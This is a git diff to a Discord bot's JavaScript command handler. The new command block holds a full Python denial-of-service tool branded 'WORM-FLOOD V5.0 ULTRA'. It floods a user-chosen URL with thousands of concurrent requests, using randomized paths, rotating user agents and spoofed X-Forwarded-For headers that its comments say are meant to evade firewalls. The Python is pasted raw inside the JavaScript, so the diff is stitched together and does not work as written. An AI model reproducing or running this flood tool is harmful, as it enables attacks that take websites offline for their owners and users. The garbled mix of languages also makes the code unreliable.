@@ -155,6 +155,157 @@ client.on('messageCreate', async (message) => {
       console.error('İşlem sırasında hata oluştu:', err);
     }
   }
+
+  // --- YENİ KOMUT BURADAN SONRA EKLENİR ---
+  if (command === 'yenikomut') {
+    // import os
+import sys
+import asyncio
+import aiohttp
+import random
+import time
+import socket
+from datetime import datetime
+
+# --- RƏNKLƏR (GÖZƏL GÖRÜNÜM) ---
+R = '\033[31m'  # Qırmızı
+G = '\033[32m'  # Yaşıl
+Y = '\033[33m'  # Sarı
+B = '\033[34m'  # Göy
+C = '\033[36m'  # Cyan
+W = '\033[37m'  # Ağ
+RESET = '\033[0m'
+
+# --- ASCII ART ---
+BANNER = f"""{R}
+ ██████╗ ██████╗  ██████╗  ███████╗
+ ██╔══██╗██╔══██╗██╔══ ██╗ ██╔════╝
+ ██║  ██║██║  ██║██║   ██║ ███████╗
+ ██║  ██║██║  ██║██║   ██║╚════ ██║
+ ██████╔╝██████╔╝ ██████╔╝ ███████║
+ ╚═════╝ ╚═════╝ ╚═════╝ ╚══════╝ {RESET}
+            {G}⚡ WORM-FLOOD V5.0 ULTRA ⚡{RESET}
+            {C}   Saniyede 20K+ Sorğu Gücü   {RESET}
+"""
+
+USER_AGENTS = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_2 like Mac OS X) AppleWebKit/605.1.15",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36"
+]
+
+class WormFlood:
+    def __init__(self):
+        self.sent_packets = 0
+        self.start_time = 0
+        self.target_url = ""
+        self.is_running = False
+
+    def clear(self):
+        os.system('cls' if os.name == 'nt' else 'clear')
+
+    async def attack_worker(self, session):
+        """Asinxron sorğu göndərəcək işçi"""
+        while self.is_running:
+            try:
+                # Random Path və Headers ilə WAF-ı (Firewall) çaşdırırıq
+                path = f"/?{random.randint(1, 9999999999)}"
+                headers = {
+                    'User-Agent': random.choice(USER_AGENTS),
+                    'Cache-Control': 'no-cache',
+                    'Accept-Encoding': 'gzip, deflate',
+                    'Connection': 'keep-alive',
+                    'X-Forwarded-For': f"{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}.{random.randint(1,255)}"
+                }
+                
+                async with session.get(self.target_url + path, headers=headers, timeout=2) as resp:
+                    self.sent_packets += 1
+            except:
+                self.sent_packets += 1 # Hətta xəta olsa belə paket göndərilib sayılır
+
+    async def stats_printer(self):
+        """Statistikaları real vaxtda göstərir"""
+        while self.is_running:
+            elapsed = time.time() - self.start_time
+            rps = self.sent_packets / elapsed if elapsed > 0 else 0
+            
+            self.clear()
+            print(BANNER)
+            print(f"{C}{'═'*50}{RESET}")
+            print(f"{W}🎯 Hedef: {G}{self.target_url}{RESET}")
+            print(f"{W}🚀 Gönderilen: {R}{self.sent_packets:,} paket{RESET}")
+            print(f"{W}⚡ hiz (RPS): {Y}{rps:,.1f} sorğu/san{RESET}")
+            print(f"{W}⏱️ zaman: {B}{elapsed:.1f} saniye{RESET}")
+            print(f"{C}{'═'*50}{RESET}")
+            print(f"{W}Durdurmak için Ctrl+C basın...{RESET}")
+            await asyncio.sleep(0.5)
+
+    async def launch(self, url, threads):
+        self.target_url = url if url.startswith("http") else "http://" + url
+        self.is_running = True
+        self.start_time = time.time()
+        self.sent_packets = 0
+
+        # TCP Bağlantı limitini artırırıq (Sistem səviyyəsində)
+        try:
+            socket.setdefaulttimeout(2)
+        except: pass
+
+        # Sürətli HTTP session qururuq
+        connector = aiohttp.TCPConnector(limit=0, ttl_dns_cache=300) 
+        async with aiohttp.ClientSession(connector=connector) as session:
+            # Thread-ləri (Task-ları) yaradırıq
+            tasks = []
+            for _ in range(threads):
+                tasks.append(asyncio.create_task(self.attack_worker(session)))
+            
+            # Statistika panelini başlatırıq
+            stats_task = asyncio.create_task(self.stats_printer())
+            
+            try:
+                await asyncio.gather(*tasks, stats_task)
+            except KeyboardInterrupt:
+                pass
+
+def main():
+    flood = WormFlood()
+    while True:
+        flood.clear()
+        print(BANNER)
+        print(f"{C}1. 🚀 Hücuma Başla{RESET}")
+        print(f"{R}0. 🚪 Çıxış{RESET}")
+        
+        choice = input(f"\n{W}Seçimin: {RESET}").strip()
+        
+        if choice == "0":
+            break
+        elif choice == "1":
+            target = input(f"{W}Hədəf URL/IP: {RESET}").strip()
+            try:
+                threads = int(input(f"{W}Thread sayı (Məs: 1000-5000): {RESET}").strip())
+            except:
+                threads = 1000
+
+            print(f"{Y}[+] Hücum hazırlanır...{RESET}")
+            time.sleep(1)
+            try:
+                asyncio.run(flood.launch(target, threads))
+            except KeyboardInterrupt:
+                print(f"\n{R}[!] Hücum dayandırıldı!{RESET}")
+
+if __name__ == "__main__":
+    # Lazım olan kitabxananı yükləyir
+    try:
+        import aiohttp
+    except ImportError:
+        os.system("pip install aiohttp")
+        import aiohttp
+
+    main()
+
+    await message.reply('Yeni komut işlədi!');
+  }
 });
 
 const token = process.env.DISCORD_TOKEN;
